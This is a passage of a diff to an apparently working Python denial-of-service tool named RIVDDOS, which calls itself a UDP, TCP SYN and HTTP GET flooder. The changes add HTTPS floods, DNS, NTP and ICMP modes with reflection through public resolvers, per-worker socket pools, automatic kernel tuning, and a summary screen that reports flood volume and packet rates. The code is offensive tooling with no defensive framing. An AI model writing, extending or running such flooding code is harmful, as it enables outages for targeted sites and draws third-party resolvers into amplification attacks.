     ] + ([("fallback", paint(f"syn off - {fallback}", PINK))] if fallback else [])
       + [("", "")] * 0,
       foot=[paint("enter to launch   ·   ctrl-c to stop", DIM)])
 
+    tls_on = "http" in chans and (args.tls == "on"
+                                  or (args.tls == "auto" and port in TLS_PORTS))
     cfg = dict(ip=ip, port=port, size=size, sndbuf=DEFAULT_BUF, fallback=fallback,
+               tls=tls_on, timeout=args.timeout or HTTP_TIMEOUT,
+               slots=HTTP_SLOTS if chans == ["http"] else MIXED_SLOTS,
                channels=chans, host=args.host_hdr or HOST_NAME,
+               pool=args.pool or POOL_DEF,
                show_http="http" in chans,
                keepalive=keepalive, syn_src=syn_src, prefix=prefix, local=local,
-               threads=threads, procs=procs)
+               threads=threads, procs=procs,
+               to_target=bool(args.amp_target))
     return cfg, mode
 
 
 def launch(cfg, mode):
     header()
-    print("  " + paint("flooding ", GREY) + grad(cfg["ip"]) + paint(f":{cfg['port']}" if cfg["port"] else "", GREY))
+    scheme = "https://" if cfg.get("tls") else ("http://" if cfg.get("show_http") else "")
+    print("  " + paint("flooding ", GREY) + paint(scheme, GREY) + grad(cfg["ip"])
+          + paint(f":{cfg['port']}" if cfg["port"] else "", GREY))
     if cfg.get("fallback"):
         print("  " + paint(f"syn off - {cfg['fallback']} · running udp only", PINK))
     print()
@@ -1187,7 +1532,7 @@ def launch(cfg, mode):
 
     stop = Flag()
     ctr = Counters()
-    box = [0, 0, 0]
+    box = [0, 0, 0, 0]
     jobs = []
     for _ in range(cfg["procs"]):
         p = mp.Process(target=proc_worker, args=(cfg, stop, ctr, cfg["threads"]), daemon=True)
@@ -1214,24 +1559,31 @@ def launch(cfg, mode):
     dur = max(time.monotonic() - t0, 0.001)
 
     rows = [
-        ("target", grad(cfg["ip"]) + (paint(f":{cfg['port']}", GREY) if cfg["port"] else "")),
+        ("target", grad(cfg["ip"]) + (paint(f":{cfg['port']}", GREY) if cfg["port"] else "")
+         + (paint("  tls", GREY) if cfg.get("tls") else "")),
         ("volume", grad(f"{box[0] / 1e9:,.2f} Gb", CYAN, PURP)),
         ("packets", paint(f"{box[1]:,}", WHITE)),
         ("duration", paint(f"{dur:.1f} s", WHITE)),
         ("average", grad(f"{box[0] / dur / 1e6:,.2f} Mb/s", CYAN, PURP)
                     + paint(f" · {box[1] / dur:,.0f} pps sent", GREY)),
-        ("refused", paint(f"{box[2]:,}", PINK if box[2] else GREY)
+        ("failed", paint(f"{box[2]:,}", PINK if box[2] else GREY)
                     + paint(" send errors", DIM)),
     ]
+    if box[3]:
+        rows.append(("timed out", paint(f"{box[3]:,}", PINK)
+                     + paint(" handshakes with no answer", DIM)))
     if cfg.get("show_http"):
-        rows.append(("reconnects", paint(f"{ctr.rc.value:,}", GREY)
-                     + paint(" http reopens", DIM)))
+        rows.append(("http", paint(f"{box[1] / dur:,.0f} req/s", WHITE)
+                     + paint(f" · {ctr.rc.value:,} reconnects", GREY)))
     if cfg.get("fallback"):
         rows.append(("fallback", paint(f"syn off - {cfg['fallback']}", PINK)))
     if ctr.dead.value:
         rows.append(("dead workers", paint(str(ctr.dead.value), PINK)))
     rate = box[1] / max(box[1] + box[2], 1)
-    if box[1] == 0:
+    if box[1] == 0 and box[3]:
+        rows.append(("verdict", paint(f"{box[3]:,} handshakes timed out - nothing answers on port "
+                                      f"{cfg['port'] or HTTP_PORT}, try -m udp", PINK)))
+    elif box[1] == 0:
         rows.append(("verdict", paint("nothing left the socket - check the target and firewall", PINK)))
     elif rate >= 0.995:
         rows.append(("verdict", grad("clean - kernel accepted everything")))
@@ -1249,12 +1601,22 @@ def main():
     ap = argparse.ArgumentParser(description="RIVDDOS - neon cyber UDP + TCP SYN + HTTP GET flooder")
     ap.add_argument("-t", "--target")
     ap.add_argument("-p", "--port", type=int)
-    ap.add_argument("-m", "--mode", choices=("udp", "syn", "http", "both", "all"))
+    ap.add_argument("-m", "--mode",
+                    choices=("udp", "bypass", "syn", "http", "dns", "ntp", "icmp",
+                             "both", "all"))
     ap.add_argument("--http-mode", choices=("per-request", "keep-alive"))
     ap.add_argument("--host-header", dest="host_hdr")
+    ap.add_argument("--tls", choices=("auto", "on", "off"), default="auto",
+                    help="auto: https on 443/8443 only")
+    ap.add_argument("--timeout", type=float, default=0.0,
+                    help="http connect/read guard in seconds (default 0.25)")
     ap.add_argument("-s", "--size", type=int, default=0)
     ap.add_argument("-n", "--threads", type=int, default=0)
     ap.add_argument("-P", "--procs", type=int, default=0)
+    ap.add_argument("--pool", type=int, default=0, help="sockets per worker (default scaled)")
+    ap.add_argument("--no-tune", action="store_true", help="skip the kernel tuning step")
+    ap.add_argument("--amp-target", action="store_true",
+                    help="dns/ntp: send at the target instead of public resolvers")
     ap.add_argument("--syn-src")
     ap.add_argument("-y", "--yes", action="store_true")
     ap.add_argument("-M", "--max", action="store_true",
@@ -1291,6 +1653,10 @@ def main():
                     port_help(port)
             cfg, mode = pick_settings(ip, port, kind, args)
 
+        args_yes.v = args.yes
+        if not args.no_tune:
+            print()
+            tune_kernel()
         if args.yes:
             pass
         else:
